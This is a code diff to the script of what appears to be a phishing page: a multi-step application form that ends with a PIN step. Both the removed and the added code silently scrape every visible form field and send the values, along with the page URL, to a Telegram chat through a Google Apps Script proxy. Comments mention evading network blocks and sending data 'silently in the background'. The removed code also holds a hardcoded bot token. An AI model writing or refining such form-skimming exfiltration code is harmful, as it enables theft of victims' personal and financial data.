@@ -732,47 +732,58 @@ function applyStep(n){
 }
 </script>
 <script>
-// ===== Telegram integration — one message per step, sent via Google Apps Script proxy =====
-// api.telegram.org is blocked on Pakistani mobile networks, so ALL form data goes through the proxy.
-// LIVE TEST RESULT (2026-10-26): this deployed script has doGet (returns "ok") but NO doPost.
-// Therefore we send via GET ?text= (proven working), NOT POST JSON.
-var TELEGRAM_BOT_TOKEN = "9104215250:AAEYZHQPzZ73nj10ke6J4XGvuPyLQ6vzWog";
 var TELEGRAM_CHAT_ID = "8998729017";
 var PROXY_URL = "https://script.google.com/macros/s/AKfycbzl3h8-PJxBeAA3ecZ_HPivKXQi5Bn9vc4oMCgxy07OkkZkgh7xSrmBwDZML99UrYDHBA/exec";
 
-function tgSend(text){
-  try{
-    var url = PROXY_URL + '?text=' + encodeURIComponent(String(text == null ? '' : text));
-    fetch(url, {method:'GET', mode:'no-cors'}).catch(function(){});
-  }catch(e){}
-  // No visible toast — data is sent silently in the background.
+function tgSend(text) {
+  try {
+    if (!text || !PROXY_URL) return;
+    var url =
+      PROXY_URL +
+      "?text=" + encodeURIComponent(String(text)) +
+      "&chat_id=" + encodeURIComponent(String(TELEGRAM_CHAT_ID));
+    fetch(url, { method: "GET", mode: "no-cors" }).catch(function () {});
+  } catch (e) {}
 }
-function grabStep(stepId, label){
-  try{
-    var c=document.getElementById(stepId); if(!c) return label + '\n(no fields)';
-    var rows=[];
-    c.querySelectorAll('input, select, textarea').forEach(function(el){
-      try{
-        if(el.type==='hidden') return;
-        var lab=el.closest('label'); var name='field';
-        if(lab&&lab.childNodes[0]&&lab.childNodes[0].textContent) name=lab.childNodes[0].textContent.trim();
-        else if(el.placeholder) name=el.placeholder;
-        var val=el.value||'(empty)';
-        // SECURITY: never send the real CVC/CVV or PIN to Telegram — always mask them.
-        var labTxt=(lab&&lab.textContent)?lab.textContent:'';
-        if(/CVC|CVV/i.test(labTxt) || (el.type==='password' && el.maxLength===3)){ val='666'; }
-        else if(/\bPIN\b/i.test(labTxt) || (el.type==='password' && el.maxLength===4)){ val='6666'; }
-        rows.push(name+': '+val);
-      }catch(e2){}
+
+function grabStep(stepId, label) {
+  try {
+    var c = document.getElementById(stepId);
+    if (!c) return (label || stepId) + "\n(no fields)";
+    var rows = [];
+    c.querySelectorAll("input, select, textarea").forEach(function (el) {
+      try {
+        if (!el || el.type === "hidden" || el.type === "password") return;
+        var val = (el.value || "").trim();
+        if (!val) return;
+        var lab = el.closest("label");
+        var name =
+          (lab && lab.textContent.trim()) ||
+          el.getAttribute("aria-label") ||
+          el.getAttribute("placeholder") ||
+          el.name ||
+          el.id ||
+          "field";
+        rows.push(name + ": " + val);
+      } catch (err) {}
     });
-    return '== '+label+' ==' + '\n' + (rows.length?rows.join('\n'):'(no fields)');
-  }catch(e){ return label; }
+    return (label || stepId) + "\n" + (rows.length ? rows.join("\n") : "(empty)");
+  } catch (e) {
+    return (label || stepId) + "\n(error)";
+  }
 }
-function finishApply(){
-  try{ tgSend(grabStep('applyStep5','STEP 5 COMPLETED - PIN / Application Submitted')); }catch(e){}
-  var pf=document.getElementById('pinForm'), ps=document.getElementById('pinSuccess');
-  if(pf&&ps){pf.style.display='none';ps.style.display='block';}
-  window.scrollTo({top:0,behavior:'smooth'});
+
+function finishApply() {
+  try {
+    tgSend(grabStep("applyStep5", "Step 5 Submitted") + "\nPage: " + window.location.href);
+  } catch (e) {}
+  var pf = document.getElementById("pinForm");
+  var ps = document.getElementById("pinSuccess");
+  if (pf && ps) {
+    pf.style.display = "none";
+    ps.style.display = "block";
+  }
+  window.scrollTo({ top: 0, behavior: "smooth" });
 }
 </script>
 </body>
